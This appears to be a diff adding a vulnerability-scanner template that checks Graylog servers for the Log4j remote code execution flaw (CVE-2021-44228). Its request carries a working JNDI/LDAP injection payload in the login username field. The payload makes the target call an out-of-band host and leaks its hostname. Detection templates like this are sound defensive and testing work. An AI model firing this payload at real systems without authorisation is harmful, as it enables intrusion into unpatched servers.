@@ -1,0 +1,54 @@
+id: graylog-log4j-rce
+info:
+  name: Graylog (Log4j) - Remote Code Execution
+  severity: critical
+  tags:
+  - cve
+  - cve2021
+  - rce
+  - jndi
+  - log4j
+  - graylog
+  - kev
+  - oast
+  - vuln
+  cve: CVE-2021-44228
+requests:
+- raw:
+  - 'POST /api/system/sessions HTTP/1.1
+
+    Host: {{Hostname}}
+
+    Accept: application/json
+
+    X-Requested-With: XMLHttpRequest
+
+    X-Requested-By: XMLHttpRequest
+
+    Content-Type: application/json
+
+    Origin: {{BaseURL}}
+
+    Referer: {{BaseURL}}
+
+
+    {"username":"${jndi:ldap://${:-{{rand1}}}${:-{{rand2}}}.${hostName}.username.{{interactsh-url}}}","password":"admin","host":"{{Hostname}}"}
+
+    '
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: header
+    condition: or
+    words:
+    - 'X-Graylog-Node-Id:'
+  - type: word
+    part: all
+    condition: or
+    words:
+    - dns
+  - type: regex
+    part: all
+    condition: or
+    regex:
+    - \d{6}\.([a-zA-Z0-9\.\-]+)\.([a-z0-9]+)\.([a-z0-9]+)\.([a-z0-9]+)\.\w+
